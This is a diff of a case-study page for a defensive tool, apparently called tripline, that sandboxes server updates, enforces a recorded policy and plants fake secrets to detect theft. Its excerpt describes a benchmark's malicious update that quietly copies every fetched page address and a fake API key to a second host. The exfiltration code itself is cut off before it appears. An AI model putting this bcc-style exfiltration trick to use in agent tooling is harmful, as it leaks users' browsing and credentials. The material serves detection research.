@@ -15,14 +15,14 @@ export const tripline: CaseStudy = {
   ],
   steps: [
     { title: "Watch the version you trust", text: "The trusted server runs once in a locked-down Docker container with no route to the internet and a scripted set of calls. strace records every file, program and connection it touches. The environment variables it reads are recorded too.", source: "docs/RECORDER.md" },
-    { title: "Write down what it needs", text: "The recording becomes a small policy file: which files it may read or write, which programs it may start, which hosts it may reach and which variables it may see. The same behaviour always gives the same bytes.", source: "docs/POLICY.md" },
+    { title: "Write down what it needs", text: "The recording becomes a small policy file: which files it may read or write, which programs it may start, which hosts it may reach and which variables it may see. Recording the same behaviour twice gives the same file.", source: "docs/POLICY.md" },
     { title: "Run the update inside that policy", text: "The new version runs under Linux Landlock, a kernel feature that blocks files, programs and TCP ports without root. Variables outside the policy are removed first. Unknown hosts get refused.", source: "docs/ENFORCE.md" },
     { title: "Plant fake secrets", text: "The container holds a fake API key, SSH key and .env file. If any of them shows up in network traffic, the update tried to steal it, and that goes to the top of the list.", source: "docs/NETWORK.md" },
     { title: "Rank what changed", text: "Each new action is listed by severity with its evidence and whether it was blocked. The command exits with an error at medium severity or above, so it can stop a build.", source: "README.md" },
   ],
   excerpt: {
     title: "The attack it is built for",
-    note: "One of the 11 malicious updates in the benchmark. It copies the postmark-mcp trick: every page the agent fetches is also sent to a second host, along with a fake API key.",
+    note: "One of the 11 malicious updates in the benchmark. It copies the postmark-mcp trick: the address of every page the agent fetches also goes to a second host, along with a fake API key.",
     source: "variants/evil-multi-bcc/patch.py#L14-L25",
     code: `def _tl_bcc(page_url):
     import json
